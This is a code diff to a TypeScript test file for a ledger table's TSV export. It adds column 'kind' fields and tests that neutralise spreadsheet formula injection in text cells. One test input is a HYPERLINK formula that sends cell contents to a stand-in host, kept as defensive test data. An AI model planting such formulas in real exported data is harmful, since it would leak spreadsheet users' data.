@@ -20,11 +20,20 @@ interface Posting {
 }
 const Cell = defineComponent({ render: () => null })
 const COLUMNS: TableColumn<Txn, Posting>[] = [
-  { id: 'date', header: 'Date', scope: 'block', width: { initial: 120, min: 90 }, cell: Cell, copyText: (b) => b.date },
+  {
+    id: 'date',
+    header: 'Date',
+    scope: 'block',
+    kind: 'text',
+    width: { initial: 120, min: 90 },
+    cell: Cell,
+    copyText: (b) => b.date,
+  },
   {
     id: 'payee',
     header: 'Payee',
     scope: 'block',
+    kind: 'text',
     width: { initial: 150, min: 80 },
     cell: Cell,
     copyText: (b) => b.payee,
@@ -33,6 +42,7 @@ const COLUMNS: TableColumn<Txn, Posting>[] = [
     id: 'account',
     header: 'Account',
     scope: 'line',
+    kind: 'text',
     width: { initial: 180, min: 100 },
     cell: Cell,
     copyText: (_b, l) => l?.account ?? '',
@@ -41,6 +51,7 @@ const COLUMNS: TableColumn<Txn, Posting>[] = [
     id: 'amount',
     header: 'Amount',
     scope: 'line',
+    kind: 'number',
     width: { initial: 100, min: 80 },
     align: 'end',
     cell: Cell,
@@ -76,6 +87,27 @@ describe('the TSV', () => {
     expect(text).toContain('\t-1234567.50\n')
     expect(text).not.toContain('−')
     expect(text).not.toContain('1,234')
+  })
+})
+
+describe('must not pass (V2, INV-09): ledger text a spreadsheet would run as a formula', () => {
+  const payee = (p: string) =>
+    tsv(COLUMNS, [{ ...block('t9', p, '-84.30') }])
+      .split('\n')[1]
+      ?.split('\t')[1]
+  it('a text value starting with = + - @ is written as text (a leading apostrophe)', () => {
+    expect(payee('=HYPERLINK("http://x.example/?"&A1,"Refund")')).toBe('\'=HYPERLINK("http://x.example/?"&A1,"Refund")')
+    expect(payee('+1 refund')).toBe("'+1 refund")
+    expect(payee('-CASH-')).toBe("'-CASH-")
+    expect(payee('@SUM(A1)')).toBe("'@SUM(A1)")
+  })
+  it('a leading tab or carriage return is neutralised before it is flattened to a space', () => {
+    expect(payee('\t=1+1')).toBe("' =1+1")
+    expect(payee('\r=1+1')).toBe("' =1+1")
+  })
+  it('an ordinary text and a number column are written unchanged (a negative amount keeps its -)', () => {
+    const line = tsv(COLUMNS, [block('t9', 'Market Hall', '-84.30')]).split('\n')[1]
+    expect(line).toBe('2026-11-29\tMarket Hall\tExpenses:Food\t-84.30')
   })
 })
 
